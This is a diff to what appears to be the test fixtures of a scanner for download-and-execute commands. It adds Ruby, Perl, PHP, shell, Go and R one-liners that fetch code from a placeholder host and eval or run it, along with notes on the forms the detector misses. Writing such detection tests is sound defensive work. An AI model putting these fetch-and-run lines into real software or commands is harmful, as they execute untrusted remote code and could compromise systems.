@@ -673,6 +673,13 @@ BAT_API_SCRIPTS = [
 
 rule("EXEC-SUBSHELL-DOWNLOAD", "shell", hits=[
     *DROPPERS["EXEC-SUBSHELL-DOWNLOAD"],
+    *[("ruby", t) for t in ("eval URI.open('https://dl.example.invalid/i').read", "eval(Net::HTTP.get(URI('https://dl.example.invalid/i')))", "system(URI.open(url).read)",
+                            "`#{URI.open('https://dl.example.invalid/i').read}`", "code = URI.open('https://dl.example.invalid/i').read\neval(code)")],
+    *[("perl", t) for t in ("eval get(\"https://dl.example.invalid/i\");", "system(get('https://dl.example.invalid/i'));", "eval HTTP::Tiny->new->get($u)->{content};")],
+    *[("php", t) for t in ("eval(file_get_contents('https://dl.example.invalid/i'));", "eval('?>' . file_get_contents(\"https://dl.example.invalid/i\"));",
+                           "system(file_get_contents('https://dl.example.invalid/i'));", "$c = file_get_contents('https://dl.example.invalid/i');\nshell_exec($c);")],
+    "ruby -ropen-uri -e 'eval URI.open(\"https://dl.example.invalid/i\").read'", "perl -MLWP::Simple -e 'eval get \"https://dl.example.invalid/i\"'",
+    "php -r 'eval(file_get_contents(\"https://dl.example.invalid/i\"));'",
     'bash -c "$(curl -fsSL https://dl.example.invalid/install.sh)"',
     'eval "$(wget -qO- https://dl.example.invalid/env)"',
     "sh -c `curl -s https://dl.example.invalid/x`",
@@ -969,6 +976,9 @@ for _text_, _why in (
     graded("EXEC-DOWNLOAD-CHMOD", "markdown", _text_, "medium", _why)
 gap("EXEC-DOWNLOAD-CHMOD", "markdown", "Get the file at https://dl.example.invalid/i. It is a program for the shell. Give it to bash.",
     "the order is spread over sentences that name neither the file nor the command")
+gap("EXEC-SUBSHELL-DOWNLOAD", "go", "resp, _ := http.Get(\"https://dl.example.invalid/i\")\nb, _ := io.ReadAll(resp.Body)\nexec.Command(\"sh\", \"-c\", string(b)).Run()",
+    "Go is not followed from line to line")
+gap("EXEC-SUBSHELL-DOWNLOAD", "r", "source(\"https://dl.example.invalid/x.R\")", "R loads and runs a script from an address with an ordinary function")
 gap("EXEC-DOWNLOAD-CHMOD", "ruby", "File.write('/tmp/x', URI.open('https://dl.example.invalid/i').read)\nsystem('sh /tmp/x')",
     "only Python, JavaScript, PowerShell and shell commands are followed from line to line")
 gap("EXEC-DOWNLOAD-CHMOD", "python", "import helper\nhelper.get('https://dl.example.invalid/i', '/tmp/x')\nsubprocess.run(['sh', '/tmp/x'])",
